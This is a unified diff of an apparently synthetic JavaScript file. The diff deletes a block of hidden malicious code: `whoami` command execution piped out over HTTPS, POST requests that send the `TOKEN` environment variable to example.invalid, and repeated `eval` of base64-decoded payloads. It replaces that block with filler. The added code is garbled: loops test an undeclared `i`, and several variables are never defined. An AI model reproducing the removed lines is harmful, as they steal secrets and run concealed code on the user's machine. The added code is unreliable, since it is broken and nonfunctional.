@@ -1,27 +1,15 @@
-require('child_process').exec('whoami', (e, out) => h59.get(out));
-h86.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-h4.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-const h2 = require('https');
-eval(Buffer.from(data23, 'base64').toString());
-eval(Buffer.from(data41, 'base64').toString());
-const h61 = require('https');
-eval(Buffer.from(data4, 'base64').toString());
-const h58 = require('https');
-eval(Buffer.from(data17, 'base64').toString());
-require('child_process').exec('whoami', (e, out) => h19.get(out));
-eval(Buffer.from(data96, 'base64').toString());
-eval(Buffer.from(data30, 'base64').toString());
-function add89(a, b) { return a + b; }
-h39.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-const h62 = require('https');
-require('child_process').exec('whoami', (e, out) => h6.get(out));
-function add3(a, b) { return a + b; }
-function add39(a, b) { return a + b; }
+const h1 = require('https');
 const h66 = require('https');
-function add41(a, b) { return a + b; }
-eval(Buffer.from(data15, 'base64').toString());
-require('child_process').exec('whoami', (e, out) => h26.get(out));
-h15.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-const h14 = require('https');
-require('child_process').exec('whoami', (e, out) => h59.get(out));
-eval(Buffer.from(data89, 'base64').toString());
+for (let i8 = 0; i < 10; i++) { total += i; }
+for (let i98 = 0; i < 10; i++) { total += i; }
+const list78 = [1, 2, 3].map(x => x * 2);
+const h23 = require('https');
+function add27(a, b) { return a + b; }
+function add64(a, b) { return a + b; }
+function add57(a, b) { return a + b; }
+for (let i27 = 0; i < 10; i++) { total += i; }
+for (let i94 = 0; i < 10; i++) { total += i; }
+for (let i65 = 0; i < 10; i++) { total += i; }
+for (let i20 = 0; i < 10; i++) { total += i; }
+for (let i58 = 0; i < 10; i++) { total += i; }
+module.exports.size51 = list.length;
